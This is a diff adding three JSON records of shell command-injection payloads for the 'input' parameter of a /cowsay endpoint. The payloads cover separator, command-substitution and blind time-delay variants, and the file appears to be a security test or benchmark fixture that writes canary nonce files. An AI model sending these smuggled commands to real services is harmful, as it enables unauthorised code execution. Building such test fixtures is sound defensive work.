@@ -1,0 +1,3 @@
+{"path": "/cowsay", "method": "GET", "location": "query", "param": "input", "raw": "'; echo {nonce} > /gt-canary/{nonce}; echo '", "decoded": "'; echo {nonce} > /gt-canary/{nonce}; echo '", "family": "separator"}
+{"path": "/cowsay", "method": "GET", "location": "query", "param": "input", "raw": "'; echo $(echo {nonce}) > /gt-canary/{nonce}; #", "decoded": "'; echo $(echo {nonce}) > /gt-canary/{nonce}; #", "family": "substitution"}
+{"path": "/cowsay", "method": "GET", "location": "query", "param": "input", "raw": "'; sleep 1; #", "decoded": "'; sleep 1; #", "family": "blind_time"}
